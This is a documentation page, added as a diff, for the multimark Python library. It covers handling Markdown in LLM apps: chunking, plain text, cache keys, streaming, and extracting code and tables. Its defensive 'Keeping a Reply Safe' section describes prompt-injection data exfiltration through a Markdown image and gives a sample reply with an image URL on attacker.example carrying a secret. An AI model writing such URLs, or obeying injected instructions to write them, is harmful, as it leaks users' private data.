@@ -1,0 +1,242 @@
+---
+title: "Markdown in LLM Apps"
+guide-section: "Advanced Usage"
+tags: [Overview, Streaming, Security]
+---
+
+An LLM application handles Markdown at both ends. The documents it gives a model to answer
+questions from are often written in it, and the model's replies nearly always are. This page goes
+through the jobs that come up along the way, and what multimark has for each. Most of them have a
+guide of their own, with the details:
+
+| Job | Use | Guide |
+|-----|--------------|-------|
+| Splitting documents for retrieval | `chunk_markdown()` | [Chunking for RAG](13-chunking.qmd) |
+| Text for embeddings and token counts | `markdown_to_plaintext()` | [Output Formats](04-output-formats.qmd#plain-text) |
+| Cache keys and finding copies | `markdown_to_commonmark()` | [Output Formats](04-output-formats.qmd#commonmark-normalization) |
+| Showing a reply as it streams | `partial=True` and `heal()` | [Streaming LLM Output](11-streaming.qmd) |
+| Keeping a reply from leaking data | `url_filter=` | [Security Considerations](07-security.qmd) |
+| Getting the code out of a reply | `extract_code()` | [Extracting Code Blocks](12-extracting-code.qmd) |
+| Getting the tables out of a reply | `extract_tables()` | [Extracting Tables](15-extracting-tables.qmd) |
+| Sending a reply's tree to a front end | `markdown_to_json()` | [JSON and mdast](14-json-ast.qmd) |
+
+## The Documents Going In
+
+### Chunks for Retrieval
+
+Retrieval-augmented generation (RAG) splits documents into chunks ahead of time, and puts the
+chunks that best match a question into the prompt. `chunk_markdown()` cuts a document at its
+headings, which it finds by parsing (so a `#` comment in a code block isn't one), and records the
+headings that each chunk is under:
+
+```{python}
+from multimark import chunk_markdown
+
+doc = """\
+# Deploying
+
+## Installing
+
+Install the app with `pip install myapp`.
+
+## Configuring
+
+Settings are read from `config.toml`.
+"""
+
+[(chunk.headings, chunk.text) for chunk in chunk_markdown(doc)]
+```
+
+With `max_length=`, a long section is cut between its blocks, so a paragraph, code block, or table
+is never cut in two, and `length=` takes a function that counts tokens.
+
+### Plain Text for Embeddings and Token Counts
+
+Markup costs tokens, and means little to an embedding model. `markdown_to_plaintext()` keeps the
+text and leaves out the markup: the markers for headings and emphasis, code fences, and the URLs
+of links and images (an image is its description):
+
+````{python}
+from multimark import markdown_to_plaintext
+
+section = """\
+## Installing
+
+Install it with **pip**, as the [installation guide](https://posit-dev.github.io/multimark/user-guide/installation.html) explains:
+
+```bash
+pip install multimark
+```
+
+![The install, in a terminal](https://posit-dev.github.io/multimark/assets/install.png)
+"""
+
+text = markdown_to_plaintext(section)
+print(text)
+print(len(section), "characters before and", len(text), "after")
+````
+
+Tables keep their pipes, though, and task lists their `[x]` and `[ ]`.
+
+### Cache Keys and Finding Copies
+
+Markdown has more than one way to write most things: `*` or `_` for emphasis, `-`, `*`, or `+`
+for a bullet, and a heading underlined or marked with `#`. `markdown_to_commonmark()` writes a
+document one way, so a hash of what it writes is a key for the content, whichever way it was
+written. That makes a cache key for a prompt that holds a document, or a way to find the copies
+of a document in a corpus:
+
+```{python}
+import hashlib
+
+from multimark import markdown_to_commonmark
+
+
+def content_key(text):
+    normalized = markdown_to_commonmark(text, width=80)
+    return hashlib.sha256(normalized.encode()).hexdigest()[:16]
+
+
+copies = [
+    "Setup\n=====\n\n* Install it\n* Run it,\n  then check it\n",
+    "# Setup\n\n- Install it\n- Run it, then check it\n",
+    "# Setup   \n\n\n+ Install it\n+ Run it, then\n  check it",
+]
+
+[content_key(text) for text in copies]
+```
+
+With `width=`, the paragraphs are wrapped again too, so text that was wrapped differently gets
+the same key.
+
+## The Replies Coming Out
+
+### Showing a Reply as It Streams
+
+A chat interface renders the reply after each chunk of it arrives, and the reply so far ends in
+markup that isn't finished, like a bold phrase without its closing `**`. With `partial=True`, the
+renderers close what's left open first, so the reply shows as the finished one will:
+
+```{python}
+from multimark import markdown_to_html
+
+markdown_to_html("Run **`pip install multi", partial=True)
+```
+
+Once the reply is complete, render it one last time without `partial=True`.
+
+### Keeping a Reply Safe
+
+A reply can't be trusted any more than the documents and web pages that the model read on the
+way to writing it, since instructions hidden in them can steer what it writes. multimark leaves
+out raw HTML and `javascript:` links unless `unsafe=True`, but an image still loads from wherever
+its URL points, as soon as the reply is shown. That's how a prompt injection gets data out of a
+chat: the model is led to write an image whose URL holds something private from the conversation.
+`url_filter=` decides where each link and image may point, here keeping the links and dropping
+the images:
+
+```{python}
+reply = """\
+Here's the [report](https://posit.co/reports/q3) you asked for.
+![](https://attacker.example/log?d=the-secret-from-earlier)
+"""
+
+print(markdown_to_html(reply, url_filter=lambda url, image: None if image else url))
+```
+
+`markdown_to_json()` takes `url_filter=` too, and it and `Table.to_gt()` leave out raw HTML and
+dangerous URLs as the renderers do.
+
+### Taking What's Needed Out of a Reply
+
+A reply often holds something to use, and not only to show: a script to run, or a table of
+results. `extract_code()` and `extract_tables()` find them by parsing, so they get right what
+regular expressions tend to get wrong, like a code block or table in a list item:
+
+````{python}
+from multimark import extract_code, extract_tables
+
+reply = """\
+Here's a script that counts the words in each file:
+
+```python
+import sys
+
+for path in sys.argv[1:]:
+    print(path, len(open(path).read().split()))
+```
+
+On the files in `docs/`, it gives:
+
+| File       | Words |
+|------------|------:|
+| `intro.md` |   512 |
+| `setup.md` |  1204 |
+"""
+
+[(block.lang, block.code) for block in extract_code(reply)]
+````
+
+```{python}
+extract_tables(reply)[0].to_polars()
+```
+
+For anything else, the parsed tree has it. Here are the links that a reply cites:
+
+```{python}
+from multimark import NodeType, parse
+
+reply = """\
+The [CommonMark spec](https://spec.commonmark.org) defines the syntax, and
+[GFM](https://github.github.com/gfm/) adds tables and task lists to it.
+"""
+
+[node.url for event, node in parse(reply).walk() if event == "enter" and node.type == NodeType.LINK]
+```
+
+### Sending the Tree to a Front End
+
+A JavaScript front end or a pipeline of tools can take the reply as a tree, rather than as text
+or HTML. `markdown_to_json()` writes the tree in [mdast](https://github.com/syntax-tree/mdast)'s
+format, which remark and the rest of the unified ecosystem use, so the front end can render it
+with remark's plugins:
+
+```{python}
+from multimark import markdown_to_json
+
+markdown_to_json("A **bold** move")
+```
+
+## Speed
+
+All of these parse the text with cmark-gfm, in C, so a reply of a few kilobytes renders in a
+fraction of a millisecond, with `partial=True` or without. That's fast enough to render the whole
+reply again after each chunk that streams in, which is the simplest way to show it. To render many
+documents at once, as in a conversation's
+history, `markdown_to_html_batch()` renders them in one call with the GIL released, across
+threads with `workers=` (it doesn't take `extensions=` yet). See [Performance](09-performance.qmd)
+for the benchmarks.
+
+## In the Browser
+
+PyPI has a multimark wheel for [Pyodide](https://pyodide.org) 314, the Python that runs in a web
+browser, so `micropip` installs it there:
+
+```python
+import micropip
+
+await micropip.install("multimark")
+```
+
+## On the Command Line
+
+The `multimark` command takes a reply on stdin, which suits a shell pipeline with an LLM command
+line tool like [llm](https://llm.datasette.io). `--extract-code` writes the code from a reply's
+code blocks, and `--to plaintext` and `--to json` write its text and tree:
+
+```bash
+llm "Write a Python script that counts the words in a file" \
+  | multimark --extract-code --lang python > count_words.py
+```
+
+See [Command-Line Interface](06-cli.qmd) for the rest of its options.
